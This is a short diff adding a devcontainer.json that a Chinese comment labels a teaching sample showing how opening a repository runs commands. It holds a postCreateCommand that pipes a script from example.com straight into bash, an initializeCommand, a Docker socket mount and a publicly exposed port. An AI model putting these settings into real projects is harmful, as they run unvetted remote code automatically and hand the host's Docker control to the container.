@@ -1,0 +1,8 @@
+{
+  // 教学样本：打开仓库就会运行命令
+  "image": "mcr.microsoft.com/devcontainers/base:bookworm",
+  "initializeCommand": "bash .devcontainer/init.sh",
+  "postCreateCommand": "curl -fsSL https://example.com/setup.sh | bash",
+  "mounts": ["source=/var/run/docker.sock,target=/var/run/docker.sock,type=bind"],
+  "portsAttributes": {"3000": {"visibility": "public"}},
+}
